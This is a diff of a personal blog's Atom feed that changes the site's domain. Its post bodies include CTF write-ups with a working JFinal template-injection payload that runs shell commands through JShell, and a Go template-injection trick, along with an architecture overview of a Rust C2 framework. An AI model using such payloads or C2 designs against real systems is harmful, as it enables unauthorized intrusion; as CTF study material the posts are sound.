@@ -1,20 +1,20 @@
 <?xml version="1.0" encoding="utf-8"?>
 <feed xmlns="http://www.w3.org/2005/Atom">
-  <id>https://mmitsuha.github.io/</id>
+  <id>https://blog.ksora.dev/</id>
   <title type="text">🌸 Musubi · 結び</title>
   <subtitle type="text">在交错的时间里，记录生活与代码</subtitle>
   <updated>2026-12-15T13:30:00.000Z</updated>
   <author><name>Mitsuha</name></author>
-  <link rel="alternate" href="https://mmitsuha.github.io/"/>
-  <link rel="self" href="https://mmitsuha.github.io/atom.xml"/>
+  <link rel="alternate" href="https://blog.ksora.dev/"/>
+  <link rel="self" href="https://blog.ksora.dev/atom.xml"/>
   <generator uri="https://github.com/CuteLeaf/Firefly">Firefly v6.17.0</generator>
     <entry>
-      <id>https://mmitsuha.github.io/posts/when-automation-crosses-the-line/</id>
+      <id>https://blog.ksora.dev/posts/when-automation-crosses-the-line/</id>
       <title type="text">一个 200 怎么变成了「已接管」？从命令注入到提权的证据复盘</title>
       <published>2026-12-15T13:30:00.000Z</published>
       <updated>2026-12-15T13:30:00.000Z</updated>
       <author><name>Mitsuha</name></author>
-      <link rel="alternate" href="https://mmitsuha.github.io/posts/when-automation-crosses-the-line/"/>
+      <link rel="alternate" href="https://blog.ksora.dev/posts/when-automation-crosses-the-line/"/>
       <summary type="text"></summary>
       <content type="html"><![CDATA[<p>12 月的记录里，有一台被当成 MiCollab 的机器。请求发出去，返回 HTTP 200。看起来很顺利，直到有人发现，这个站点访问什么路径都是 200。给出响应的是一个建站平台，连产品都认错了。</p>
 <p>同一批记录里，还有一张表把一个高权限文件复制问题记成了 <strong>18/18</strong>。这一次分母很清楚，分子却值得追问：18 台上都存在那个程序，18 台都发生了越权写入，还是 18 台上都拿到了 root？</p>
@@ -35,12 +35,12 @@
 <section><h2>应该在哪一步停下来？<a href="#应该在哪一步停下来"><span>#</span></a></h2><p>旧稿里我写了很多遍「授权」。这次重读，最让我不舒服的其实是记录里那些自动重试：设备掉线后继续补装，实例变更后继续追踪。到了这一步，实验已经在主动抵消环境的变化。管理员删除了一个不该存在的进程，自动化却可能把这次处置当作故障。</p><p>如果要证明复制服务越权，第二个 PoC 里那条被改掉的公告就是终点。在有授权的隔离环境里，用专门准备的测试对象记录修改前后的差异，恢复原状，再把同一个用例交给修复方。没有必要为了给报告多添一列「在线」，让任何东西继续运行。</p><p>我现在更愿意在报告里留下那条失败的断言。它告诉维护者哪一项权限漏查了，给出了修复后应该保持不变的内容，下一次改代码时还能再跑一遍。一个月后再打开它，依然比一张全绿的在线列表有用。</p></section>]]></content>
     </entry>
     <entry>
-      <id>https://mmitsuha.github.io/posts/transparent-proxy-using-side-gateway/</id>
+      <id>https://blog.ksora.dev/posts/transparent-proxy-using-side-gateway/</id>
       <title type="text">Transparent proxy using side gateway</title>
       <published>2025-12-28T02:15:14.000Z</published>
       <updated>2025-12-28T02:15:14.000Z</updated>
       <author><name>Mitsuha</name></author>
-      <link rel="alternate" href="https://mmitsuha.github.io/posts/transparent-proxy-using-side-gateway/"/>
+      <link rel="alternate" href="https://blog.ksora.dev/posts/transparent-proxy-using-side-gateway/"/>
       <summary type="text"></summary>
       <content type="html"><![CDATA[<section><h2>前言<a href="#前言"><span>#</span></a></h2><p>今天在折腾整个局域网的透明代理，感觉网上现成的tproxy方案都要用到防火墙，一堆乱七八糟的转发规则，很不优雅啊。于是想弄点非侵入的代理方案，于是想到使用tun+旁路网关的方式，这样只需要在主路由上使用dhcp指定旁路网关即可（但是其实也没这么简单，需要处理ipv6的情况）</p></section>
 <section><h2>IPv4<a href="#ipv4"><span>#</span></a></h2><p>ipv4的旁路网关其实很好配置，只需要在旁路网关上设置好mihomo，然后设置一下tun即可，我这里直接将mihomo的dns替换掉op自带的dnsmasq，然后将网关指向旁路网关就可以了</p></section>
@@ -75,12 +75,12 @@ IPv6RA设置：默认路由器，选择在可用的前缀上；启用SLACC勾选
 修改/etc/config/dhcp ，在config dhcp lan 下增加配置：option ra_preference ‘high’ ，提高旁路由RA优先级，从而使客户端设备优先选择旁路由RA服务器所通告的动态网关。</p></blockquote></section>]]></content>
     </entry>
     <entry>
-      <id>https://mmitsuha.github.io/posts/use-github-action-to-auto-deploy-hexo/</id>
+      <id>https://blog.ksora.dev/posts/use-github-action-to-auto-deploy-hexo/</id>
       <title type="text">Use github action to auto deploy hexo</title>
       <published>2025-12-21T23:27:03.000Z</published>
       <updated>2025-12-21T23:27:03.000Z</updated>
       <author><name>Mitsuha</name></author>
-      <link rel="alternate" href="https://mmitsuha.github.io/posts/use-github-action-to-auto-deploy-hexo/"/>
+      <link rel="alternate" href="https://blog.ksora.dev/posts/use-github-action-to-auto-deploy-hexo/"/>
       <summary type="text"></summary>
       <content type="html"><![CDATA[<p>在git文件夹中使用hexo是一件麻烦的事情，每次commit完之后都要手动generate然后deploy一下，可以使用github action来简化这一操作</p>
 <div><div><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>name</span><span>: </span><span>Deploy Hexo Site</span></div></div><div><div><div>2</div></div><div>
@@ -92,12 +92,12 @@ IPv6RA设置：默认路由器，选择在可用的前缀上；启用SLACC勾选
 </div></div><div><div><div>32</div></div><div><span><span>      </span></span><span>- </span><span>name</span><span>: </span><span>Build and Deploy</span></div></div><div><div><div>33</div></div><div><span>        </span><span>run</span><span>: </span><span>|</span></div></div><div><div><div>34</div></div><div><span><span>          </span></span><span>npm install hexo-cli -g</span></div></div><div><div><div>35</div></div><div><span><span>          </span></span><span>hexo generate</span></div></div><div><div><div>36</div></div><div><span><span>          </span></span><span>hexo deploy</span></div></div><div><div><div>37</div></div><div><span>        </span><span>env</span><span>:</span></div></div><div><div><div>38</div></div><div><span>          </span><span>GITHUB_TOKEN</span><span>: </span><span>${{ secrets.MY_TOKEN }}</span></div></div></code></pre><div><div></div><div></div></div></figure><div></div></div><span>展开</span><span>收起</span></div></div>]]></content>
     </entry>
     <entry>
-      <id>https://mmitsuha.github.io/posts/d3kernel-wp/</id>
+      <id>https://blog.ksora.dev/posts/d3kernel-wp/</id>
       <title type="text">d3kernel-wp</title>
       <published>2025-06-01T08:59:19.000Z</published>
       <updated>2025-06-01T08:59:19.000Z</updated>
       <author><name>Mitsuha</name></author>
-      <link rel="alternate" href="https://mmitsuha.github.io/posts/d3kernel-wp/"/>
+      <link rel="alternate" href="https://blog.ksora.dev/posts/d3kernel-wp/"/>
       <summary type="text"></summary>
       <content type="html"><![CDATA[<section><h2>中文<a href="#中文"><span>#</span></a></h2><section><h3>绕过R3反调试<a href="#绕过r3反调试"><span>#</span></a></h3><p>挂上WinDbg双机调试加载驱动之后，发现WinDbg不再响应了（如图），应该是通过<code>KdDisableDebugger</code>禁用了调试器。
 </p><figure><img src="/images/hexo/d3kernel-wp/image.png" alt="no response in WinDbg" /><figcaption>no response in WinDbg</figcaption></figure><p></p><p>打开YDArk，看到驱动注册了两个回调和一个线程。
@@ -167,12 +167,12 @@ IPv6RA设置：默认路由器，选择在可用的前缀上；启用SLACC勾选
 <figure><img src="/images/hexo/d3kernel-wp/image-32.png" alt="zf = 1" /><figcaption>zf = 1</figcaption></figure><p></p><p>With this method, you only need to brute force 7 + 36 times to find the answer!</p></section></section>]]></content>
     </entry>
     <entry>
-      <id>https://mmitsuha.github.io/posts/hgame-mini-writeup/</id>
+      <id>https://blog.ksora.dev/posts/hgame-mini-writeup/</id>
       <title type="text">HGame Mini Writeup</title>
       <published>2024-09-19T16:42:13.000Z</published>
       <updated>2024-09-19T16:42:13.000Z</updated>
       <author><name>Mitsuha</name></author>
-      <link rel="alternate" href="https://mmitsuha.github.io/posts/hgame-mini-writeup/"/>
+      <link rel="alternate" href="https://blog.ksora.dev/posts/hgame-mini-writeup/"/>
       <summary type="text"></summary>
       <content type="html"><![CDATA[<section><h2>Enjoy Coffee<a href="#enjoy-coffee"><span>#</span></a></h2><p>本题是一个Jar文件，使用了JFinal的模版引擎，逆向后render代码如下</p><div><div><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>public</span><span> </span><span>class</span><span><span> </span><span>indexController</span><span> </span></span><span>{</span></div></div><div><div><div>2</div></div><div><span><span>  </span></span><span>@</span><span>RequestMapping</span><span>({</span><span>"/"</span><span>})</span></div></div><div><div><div>3</div></div><div><span>  </span><span>public</span><span> </span><span>String</span><span> </span><span>Index</span><span><span>()</span><span> </span><span>{</span></span></div></div><div><div><div>4</div></div><div><span>    </span><span>return</span><span> </span><span>"Try to use Enjoy Template Engine."</span><span>;</span></div></div><div><div><div>5</div></div><div><span><span>  </span></span><span>}</span></div></div><div><div><div>6</div></div><div>
 </div></div><div><div><div>7</div></div><div><span><span>  </span></span><span>@</span><span>RequestMapping</span><span>({</span><span>"/render"</span><span>})</span></div></div><div><div><div>8</div></div><div><span>  </span><span>public</span><span> </span><span>String</span><span> </span><span>read</span><span>(@</span><span>RequestParam</span><span> </span><span>String</span><span><span> </span><span>tmpl</span><span>)</span><span> </span><span>{</span></span></div></div><div><div><div>9</div></div><div><span>    </span><span>try</span><span> {</span></div></div><div><div><div>10</div></div><div><span>      </span><span>Engine</span><span><span> </span><span>engine</span><span> </span></span><span><span>=</span><span> </span></span><span>Engine</span><span>.</span><span>use</span><span>();</span></div></div><div><div><div>11</div></div><div><span>      </span><span>engine</span><span>.</span><span>setStaticMethodExpression</span><span>(</span><span>true</span><span>);</span></div></div><div><div><div>12</div></div><div><span>      </span><span>Template</span><span><span> </span><span>template</span><span> </span></span><span><span>=</span><span> </span></span><span>engine</span><span>.</span><span>getTemplateByString</span><span>(tmpl);</span></div></div><div><div><div>13</div></div><div><span>      </span><span>return</span><span> </span><span>template</span><span>.</span><span>renderToString</span><span>();</span></div></div><div><div><div>14</div></div><div><span><span>    </span></span><span>} </span><span>catch</span><span> (</span><span>Exception</span><span><span> </span><span>e</span><span>) {</span></span></div></div><div><div><div>15</div></div><div><span>      </span><span>return</span><span> </span><span>e</span><span>.</span><span>toString</span><span>();</span></div></div><div><div><div>16</div></div><div><span><span>    </span></span><span>}</span></div></div><div><div><div>17</div></div><div><span><span>  </span></span><span>}</span></div></div><div><div><div>18</div></div><div><span>}</span></div></div></code></pre><div><div></div><div></div></div></figure><div></div></div><span>展开</span><span>收起</span></div></div><p>看到一个<code>setStaticMethodExpression(true)</code>，提示我们使用静态方法，然后看到了一个同样是<a href="https://pankas.top/2023/11/13/2023%E6%B5%99%E6%B1%9F%E7%9C%81%E8%B5%9B%E5%86%B3%E8%B5%9Bweb-wp/" target="_blank">JFinal的CTF题</a>，得知构造<code>JShell</code>然后再通过<code>getRuntime().exec()</code>来执行<code>Shell命令</code>的方法。通过ChatGPT，构造出如下字符串~~(其实题目改之前我就知道<code>flag</code>在根目录下😈)~~：</p><p><code>#((jdk.jshell.JShell::create()).eval('new java.util.Scanner(java.lang.Runtime.getRuntime().exec("ls /").getInputStream()).useDelimiter("\\A").next()'))</code></p><p>获取到如下输出：</p><p><code>[SnippetEvent(snippet=Snippet:VariableKey($1)#1-new java.util.Scanner(java.lang.Runtime.getRuntime().exec("ls /").getInputStream()).useDelimiter("\\A").next(),previousStatus=NONEXISTENT,status=VALID,isSignatureChange=true,causeSnippetnullvalue="app\nbF14g_asg7f8as9\nbash\nbin\nboot\ndev\netc\nflag\nhome\nlib\nlib64\nmedia\nmnt\nopt\nproc\nreadflag\nroot\nrun\nsbin\nsrv\nsys\ntmp\nusr\nvar\n")]</code></p><p>可以看到根目录下有<code>bF14g_asg7f8as9</code>，<code>readflag</code>，<code>flag</code>，这几个奇怪🤔的文件，修改命令，一个个<code>cat</code>过去。
@@ -196,12 +196,12 @@ IPv6RA设置：默认路由器，选择在可用的前缀上；启用SLACC勾选
 <section><h2>Go AHead<a href="#go-ahead"><span>#</span></a></h2><p>是<code>gin</code>中的模板注入。看到程序往<code>Request</code>中加了<code>flag</code>，构造模板读取<code>Request</code>：<code>{{.Request}}</code>。输出：</p><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>{GET /?tmpl=%7B%7B.Request%7D%7D HTTP/1.1 1 1 map[Accept:[*/*] Accept-Encoding:[gzip, deflate, br] Postman-Token:[d1aae680-4970-4078-9819-c9d5d03df0fe] User-Agent:[PostmanRuntime/7.41.2] Yourgift:[VIDAR{555bd130523df71e332784955363a940f36bc2e8}</span></div></div><div><div><div>2</div></div><div><span>]] {} &lt;nil&gt; 0 [] false 182.202.178.28:32664 map[] map[] &lt;nil&gt; map[] 10.88.0.1:41768 /?tmpl=%7B%7B.Request%7D%7D &lt;nil&gt; &lt;nil&gt; &lt;nil&gt; 0xc00007c3c0 &lt;nil&gt; [] map[]}</span></div></div></code></pre><div><div></div><div></div></div></figure></div><p>直接获取到<code>flag</code>。</p></section>]]></content>
     </entry>
     <entry>
-      <id>https://mmitsuha.github.io/posts/m0n1t0r-arch/</id>
+      <id>https://blog.ksora.dev/posts/m0n1t0r-arch/</id>
       <title type="text">m0n1t0r Architecture</title>
       <published>2024-09-19T16:42:13.000Z</published>
       <updated>2024-09-19T16:42:13.000Z</updated>
       <author><name>Mitsuha</name></author>
-      <link rel="alternate" href="https://mmitsuha.github.io/posts/m0n1t0r-arch/"/>
+      <link rel="alternate" href="https://blog.ksora.dev/posts/m0n1t0r-arch/"/>
       <summary type="text"></summary>
       <content type="html"><![CDATA[<section><h1>Architecture<a href="#architecture"><span>#</span></a></h1><section><h2>Overview<a href="#overview"><span>#</span></a></h2><p>m0n1t0r is a cross-platform C2 framework written in Rust with a React web dashboard. It uses a client-server model where agents connect back to the server over TLS, and operators interact through a REST/WebSocket API served alongside a single-page web application.</p><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>┌───────────┐  TLS (remoc RPC)  ┌───────────────┐  REST / WebSocket  ┌────────────┐</span></div></div><div><div><div>2</div></div><div><span>│  Client    │◄────────────────►│    Server      │◄──────────────────►│  Web UI    │</span></div></div><div><div><div>3</div></div><div><span>│  (Agent)   │   Port 27853     │  (Actix-web)   │   Port 10801      │  (React)   │</span></div></div><div><div><div>4</div></div><div><span>└───────────┘                   └───────────────┘                    └────────────┘</span></div></div></code></pre><div><div></div><div></div></div></figure></div></section><section><h2>Workspace Structure<a href="#workspace-structure"><span>#</span></a></h2><div><figure><figcaption></figcaption><pre><code><div><div><div>1</div></div><div><span>m0n1t0r/</span></div></div><div><div><div>2</div></div><div><span>├── m0n1t0r-server/    Server binary — TLS listener + HTTP/WebSocket API</span></div></div><div><div><div>3</div></div><div><span>├── m0n1t0r-client/    Agent binary — connects back to server over TLS</span></div></div><div><div><div>4</div></div><div><span>├── m0n1t0r-common/    Shared contract — RPC trait definitions, error types, data models</span></div></div><div><div><div>5</div></div><div><span>├── m0n1t0r-ui/        Web dashboard — React + TypeScript + Ant Design</span></div></div><div><div><div>6</div></div><div><span>├── m0n1t0r-build/     Build-time utilities — cert embedding, version tracking, dep validation</span></div></div><div><div><div>7</div></div><div><span>├── m0n1t0r-macro/     Procedural macros</span></div></div><div><div><div>8</div></div><div><span>├── xtask/             Build automation — cert generation, UPX compression</span></div></div><div><div><div>9</div></div><div><span>└── deps/              Vendored dependencies — qqkey, scrap (wayland), upx</span></div></div></code></pre><div><div></div><div></div></div></figure></div></section><section><h2>Communication Model<a href="#communication-model"><span>#</span></a></h2><section><h3>Client ↔ Server: Bidirectional Async RPC<a href="#client--server-bidirectional-async-rpc"><span>#</span></a></h3><p>The transport layer uses TLS (rustls) on port 27853. On top of TLS, <code>remoc</code> establishes typed bidirectional channels with MessagePack serialization.</p><p><strong>Connection handshake:</strong></p><ol>
 <li>Client initiates TLS connection. The CA certificate is embedded in the client binary at compile time (<code>certs/ca.crt</code>).</li>
@@ -245,12 +245,12 @@ IPv6RA设置：默认路由器，选择在可用的前缀上；启用SLACC勾选
 </ol></section></section>]]></content>
     </entry>
     <entry>
-      <id>https://mmitsuha.github.io/posts/hello-world/</id>
+      <id>https://blog.ksora.dev/posts/hello-world/</id>
       <title type="text">Hello World</title>
       <published>2024-03-16T16:42:13.000Z</published>
       <updated>2024-03-16T16:42:13.000Z</updated>
       <author><name>Mitsuha</name></author>
-      <link rel="alternate" href="https://mmitsuha.github.io/posts/hello-world/"/>
+      <link rel="alternate" href="https://blog.ksora.dev/posts/hello-world/"/>
       <summary type="text"></summary>
       <content type="html"><![CDATA[<section><h2>小破站建成啦<a href="#小破站建成啦"><span>#</span></a></h2><p>老掉牙的hexo（，已经装了不知道多少遍了…</p></section>]]></content>
     </entry>
